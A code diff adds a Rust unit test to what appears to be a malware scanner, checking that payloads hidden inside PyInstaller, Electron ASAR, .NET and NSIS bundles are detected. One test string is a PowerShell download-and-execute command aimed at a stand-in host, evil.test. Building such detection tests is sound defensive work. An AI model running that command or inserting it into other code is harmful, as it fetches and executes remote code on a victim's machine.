@@ -1417,6 +1417,28 @@ fn rtf_html_and_udf_members_are_scanned() {
 }
 
 #[test]
+fn payloads_inside_programs_are_scanned() {
+    use crate::bundles::tests::{asar_file, dotnet_exe, nsis_exe, pyinstaller_exe};
+    let d = tmp();
+    let ps = b"IEX (New-Object Net.WebClient).DownloadString('http://evil.test/a')";
+    std::fs::write(d.join("py.exe"), pyinstaller_exe(ps, &[("payload", b"xx SPINY_TEST_MARKER_42 xx")])).unwrap();
+    std::fs::write(d.join("app.asar"), asar_file(&[("main.js", b"require('./x')"), ("bin/drop.exe", BAD)])).unwrap();
+    std::fs::write(d.join("net.exe"), dotnet_exe(&[("Payload.dll", BAD), ("App.deps.json", b"{}")])).unwrap();
+    std::fs::write(d.join("setup.exe"), nsis_exe(&[b"script", BAD])).unwrap();
+    // clean ones: an ordinary PyInstaller tool and an Electron app
+    std::fs::write(d.join("tool.exe"), pyinstaller_exe(b"print('hello')", &[("json.decoder", b"import re")])).unwrap();
+    std::fs::write(d.join("clean.asar"), asar_file(&[("index.js", b"const { app } = require('electron'); app.whenReady()")])).unwrap();
+    let rule = r#"rule Test_Marker { strings: $a = "SPINY_TEST_MARKER_42" condition: $a }"#;
+    assert_eq!(run(&d, &sigs(Some(rule)), None, &HashSet::new()), [
+        t("threat", "Script: Downloads and runs code", "py.exe > main.pyc"),
+        t("threat", "Test-Bad", "app.asar > bin/drop.exe"),
+        t("threat", "Test-Bad", "net.exe > Payload.dll"),
+        t("threat", "Test-Bad", "setup.exe > file1.bin"),
+        t("threat", "YARA: Test_Marker", "py.exe > PYZ-00.pyz/payload.pyc"),
+    ]);
+}
+
+#[test]
 fn container_signatures_need_their_container_type() {
     let d = tmp();
     let member = b"SPINY member payload";
